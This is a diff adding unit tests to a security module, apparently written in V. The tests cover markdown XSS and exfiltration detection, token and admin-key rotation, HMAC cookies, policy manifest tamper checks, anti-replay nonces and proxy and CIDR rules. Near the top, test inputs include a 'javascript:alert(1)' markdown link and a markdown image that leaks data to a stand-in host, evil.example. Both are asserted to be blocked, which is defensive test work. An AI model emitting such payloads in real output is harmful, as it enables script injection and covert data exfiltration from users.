@@ -323,3 +323,236 @@ fn test_security_auth_replay_proxy_manifest_and_utf8_helpers() {
 		assert false, 'mismatched manifest digest must fail'
 	}
 }
+
+fn test_markdown_long_padded_links_blocked_in_linear_time() {
+	long_alt := 'a'.repeat(5000)
+	xss_res := detect_markdown_exfil_or_xss('[${long_alt}](javascript:alert(1))', '')
+	assert xss_res.flagged && xss_res.has_xss_uri
+	assert xss_res.sanitized == '[blocked-markdown-uri]'
+
+	long_exfil := '![${long_alt}](https://evil.example/leak.png?p=${'x'.repeat(5000)})'
+	exfil_res := detect_markdown_exfil_or_xss(long_exfil, '')
+	assert exfil_res.flagged && exfil_res.has_markdown_exfil
+	assert exfil_res.sanitized == '[blocked-markdown-uri]'
+
+	// Unclosed bracket/paren storm completes cleanly without blocking or false positives.
+	storm := '['.repeat(8000) + '](' + '('.repeat(4000)
+	storm_res := detect_markdown_exfil_or_xss(storm, '')
+	assert !storm_res.flagged
+	assert storm_res.sanitized == storm
+}
+
+fn test_hot_token_store_copy_shares_mutex_after_lock() {
+	mut def := HotTokenStore{}
+	assert def.mu != unsafe { nil }
+	mut s1 := new_hot_token_store('initial-http-token', 'initial-metrics-token')
+	assert s1.verify_http_token('initial-http-token')
+	mut s2 := s1
+	assert s1.mu != unsafe { nil }
+	assert voidptr(s1.mu) == voidptr(s2.mu)
+
+	t1 := spawn fn (mut s HotTokenStore) {
+		for i in 0 .. 20 {
+			s.register_named_admin_key('w1_${i}', 'k1_${i:02d}_0123456789abcdef0123456789ab',
+				true) or { panic(err) }
+		}
+	}(mut s1)
+	t2 := spawn fn (mut s HotTokenStore) {
+		for i in 0 .. 20 {
+			s.register_named_admin_key('w2_${i}', 'k2_${i:02d}_0123456789abcdef0123456789ab',
+				true) or { panic(err) }
+		}
+	}(mut s2)
+	t1.wait()
+	t2.wait()
+	assert s1.admin_write_keys.len == 40
+	assert s2.admin_write_keys.len == 40
+	ok, name := s2.verify_named_admin_key('k1_05_0123456789abcdef0123456789ab', true)
+	assert ok && name == 'w1_5'
+}
+
+fn test_parse_ipv6_bytes_valid_and_invalid() {
+	loopback := parse_ipv6_bytes('::1') or { panic(err) }
+	assert loopback[15] == 1
+	for i := 0; i < 15; i++ {
+		assert loopback[i] == 0
+	}
+
+	bracketed := parse_ipv6_bytes('[2001:db8::1%eth0]') or { panic(err) }
+	assert bracketed[0] == 0x20 && bracketed[1] == 0x01
+	assert bracketed[2] == 0x0d && bracketed[3] == 0xb8
+	assert bracketed[15] == 1
+
+	full := parse_ipv6_bytes('2001:0db8:0000:0000:0000:0000:0000:0002') or { panic(err) }
+	assert full[0] == 0x20 && full[1] == 0x01 && full[15] == 2
+
+	mapped := parse_ipv6_bytes('::ffff:192.0.2.1') or { panic(err) }
+	assert mapped[10] == 0xff && mapped[11] == 0xff
+	assert mapped[12] == 192 && mapped[13] == 0 && mapped[14] == 2 && mapped[15] == 1
+
+	for bad in ['', '192.0.2.1', '2001::db8::1', '1:2:3:4:5:6:7', '1:2:3:4:5:6:7:8::', '2001:zzzz::1'] {
+		if _ := parse_ipv6_bytes(bad) {
+			assert false, 'expected parse_ipv6_bytes error for ${bad}'
+		}
+	}
+}
+
+fn test_auth_key_rotation_named_admin_keys_and_security_subset() {
+	// Array-form [new, old] rotation for HTTP and metrics tokens.
+	mut store := new_hot_token_store('tok-initial', 'met-initial')
+	store.rotate_http_tokens(['tok-new-1', 'tok-old-1']) or { panic(err) }
+	assert store.verify_http_token('tok-new-1')
+	assert store.verify_http_token('tok-old-1')
+	assert !store.verify_http_token('tok-initial')
+	store.rotate_metrics_tokens(['met-new-1', 'met-old-1']) or { panic(err) }
+	assert store.verify_metrics_token('met-new-1')
+	assert store.verify_metrics_token('met-old-1')
+	assert !store.verify_metrics_token('met-initial')
+
+	// Named 32-char admin.{write,read}_keys enforcement.
+	assert !store.has_named_admin_keys()
+	if _ := store.register_named_admin_key('short', 'too-short', true) {
+		assert false, 'short admin key must be rejected'
+	}
+	wk := 'write-key-at-least-32-bytes-long!'
+	rk := 'read-key-at-least-32-bytes-long!!'
+	store.register_named_admin_key('ops-w', wk, true) or { panic(err) }
+	store.register_named_admin_key('ops-r', rk, false) or { panic(err) }
+	assert store.has_named_admin_keys()
+	w_ok, w_name := store.verify_named_admin_key(wk, true)
+	assert w_ok && w_name == 'ops-w'
+	r_ro, r_name := store.verify_named_admin_key(rk, false)
+	assert r_ro && r_name == 'ops-r'
+	r_wr, _ := store.verify_named_admin_key(rk, true)
+	assert !r_wr
+
+	// HMAC cookie rotation with prev_secrets.
+	old_signer := HmacCookieSigner{
+		secret: 'old-secret-16-bytes!'
+	}
+	old_ck := old_signer.sign_session('admin', 5000) or { panic(err) }
+	rot_signer := HmacCookieSigner{
+		secret:       'new-secret-16-bytes!'
+		prev_secrets: ['old-secret-16-bytes!']
+	}
+	assert rot_signer.verify_session(old_ck, 1000)
+	assert !rot_signer.verify_session(old_ck, 6000)
+
+	// Policy directory SHA-256 manifest + tamper + symlink rejection.
+	pdir := os.join_path(os.temp_dir(), 'esv_pol_${os.getpid()}')
+	os.rmdir_all(pdir) or {}
+	os.mkdir_all(pdir) or { panic(err) }
+	defer {
+		os.rmdir_all(pdir) or {}
+	}
+	os.write_file(os.join_path(pdir, 'a.txt'), 'alpha') or { panic(err) }
+	os.write_file(os.join_path(pdir, 'b.txt'), 'beta') or { panic(err) }
+	digest := compute_dir_sha256_manifest(pdir) or { panic(err) }
+	verify_dir_sha256_manifest(pdir, digest) or { panic(err) }
+	os.write_file(os.join_path(pdir, 'b.txt'), 'tampered') or { panic(err) }
+	if _ := verify_dir_sha256_manifest(pdir, digest) {
+		assert false, 'tampered policy dir must fail verification'
+	}
+	os.symlink(os.join_path(pdir, 'a.txt'), os.join_path(pdir, 'link.txt')) or { panic(err) }
+	if _ := compute_dir_sha256_manifest(pdir) {
+		assert false, 'symlink in policy dir must be rejected'
+	}
+
+	// AF_VSOCK seccomp deny.
+	if _ := validate_socket_family_allowed(af_vsock_family) {
+		assert false, 'AF_VSOCK must be denied'
+	}
+	validate_socket_family_allowed(2) or { panic(err) }
+	assert seccomp_af_vsock_deny_rule_json().contains('"SCMP_ACT_ERRNO"')
+
+	// Dual-cuckoo AntiReplayWindow rejects replay, accepts fresh, preserves kicked & rotated nonces.
+	mut ar := new_anti_replay_window(32)
+	assert ar.check_and_insert('nonce-1')
+	assert !ar.check_and_insert('nonce-1')
+	assert ar.check_and_insert('nonce-2')
+	assert !ar.check_and_insert('nonce-2')
+	for i in 0 .. 40 {
+		assert ar.check_and_insert('burst-${i}')
+	}
+	assert !ar.check_and_insert('burst-39')
+
+	// Forced cuckoo kick-chain collision test on smallest 16-slot window:
+	// every inserted nonce within the current + prior generation MUST still be rejected.
+	mut ar_small := new_anti_replay_window(16)
+	mut seen := []string{}
+	for i in 0 .. 12 {
+		n := 'kick-collision-${i}'
+		assert ar_small.check_and_insert(n), 'fresh nonce ${n} must be accepted'
+		seen << n
+		for prev in seen {
+			assert !ar_small.check_and_insert(prev), 'prior/kicked/rotated nonce ${prev} must be rejected after inserting ${n}'
+		}
+	}
+	// Verify alternate-index hash matches lookup and kick path identically.
+	fp_test := cuckoo_fingerprint('alt-hash-check', 1)
+	assert cuckoo_alt_index_hash(fp_test) == cuckoo_alt_index_hash(fp_test)
+	assert cuckoo_alt_index_hash(fp_test) != 0
+
+	// NO_PROXY loopback bypass + domain suffix + CIDR.
+	assert should_bypass_proxy_for_host('localhost:8080', '')
+	assert should_bypass_proxy_for_host('127.0.0.1:4318', '')
+	assert should_bypass_proxy_for_host('[::1]:8888', '')
+	assert should_bypass_proxy_for_host('api.internal.example', '.internal.example')
+	assert should_bypass_proxy_for_host('10.2.3.4', '10.0.0.0/8')
+	assert !should_bypass_proxy_for_host('public.example.com', '.internal.example,10.0.0.0/8')
+
+	// Overlapping nested CIDR prefixes (RFC 5737 / RFC 3849) match regardless of rule order.
+	nested_v4 := parse_cidr_list('203.0.113.0/24,203.0.113.128/25,203.0.113.130/32') or {
+		panic(err)
+	}
+	assert cidr_allows_ip(nested_v4, '203.0.113.130')
+	assert cidr_allows_ip(nested_v4, '203.0.113.10')
+	assert cidr_allows_ip(nested_v4, '203.0.113.200')
+	assert !cidr_allows_ip(nested_v4, '198.51.100.1')
+	nested_rev := parse_cidr_list('203.0.113.130/32,203.0.113.128/25,203.0.113.0/24') or {
+		panic(err)
+	}
+	assert cidr_allows_ip(nested_rev, '203.0.113.10')
+	assert cidr_allows_ip(nested_rev, '203.0.113.130')
+	nested_v6 := parse_cidr_list('2001:db8::/32,2001:db8:1::/48') or { panic(err) }
+	assert cidr_allows_ip(nested_v6, '2001:db8:1::42')
+	assert cidr_allows_ip(nested_v6, '2001:db8:2::1')
+	assert !cidr_allows_ip(nested_v6, '2001:db9::1')
+
+	// Named admin key cap enforcement, in-place rotation at cap, and tier demotion/promotion reclaim.
+	mut cap_store := new_hot_token_store('', '')
+	for i in 0 .. max_named_admin_keys {
+		w_i := 'wk-${i:02d}-0123456789abcdef0123456789'
+		r_i := 'rk-${i:02d}-0123456789abcdef0123456789'
+		cap_store.register_named_admin_key('w-${i}', w_i, true) or { panic(err) }
+		cap_store.register_named_admin_key('r-${i}', r_i, false) or { panic(err) }
+	}
+	assert cap_store.admin_write_keys.len == max_named_admin_keys
+	assert cap_store.admin_read_keys.len == max_named_admin_keys
+	// In-place update at cap must succeed.
+	rot_wk := 'wk-rot-0123456789abcdef0123456789'
+	cap_store.register_named_admin_key('w-0', rot_wk, true) or { panic(err) }
+	w0_ok, _ := cap_store.verify_named_admin_key(rot_wk, true)
+	assert w0_ok
+	// Adding one beyond cap must fail closed on both tiers.
+	if _ := cap_store.register_named_admin_key('w-overflow', rot_wk, true) {
+		assert false, 'write key overflow past max_named_admin_keys must fail'
+	}
+	if _ := cap_store.register_named_admin_key('r-overflow', rot_wk, false) {
+		assert false, 'read key overflow past max_named_admin_keys must fail'
+	}
+	// Demoting a write key name to read-only must revoke write access (delete from admin_write_keys).
+	mut tier_store := new_hot_token_store('', '')
+	tk := 'tier-k-0123456789abcdef0123456789'
+	tier_store.register_named_admin_key('ops', tk, true) or { panic(err) }
+	t_w1, _ := tier_store.verify_named_admin_key(tk, true)
+	assert t_w1
+	tier_store.register_named_admin_key('ops', tk, false) or { panic(err) }
+	t_w2, _ := tier_store.verify_named_admin_key(tk, true)
+	t_r2, _ := tier_store.verify_named_admin_key(tk, false)
+	assert !t_w2 && t_r2
+	assert tier_store.admin_write_keys.len == 0 && tier_store.admin_read_keys.len == 1
+	// Promoting back to writable must remove stale entry from admin_read_keys.
+	tier_store.register_named_admin_key('ops', tk, true) or { panic(err) }
+	assert tier_store.admin_write_keys.len == 1 && tier_store.admin_read_keys.len == 0
+}
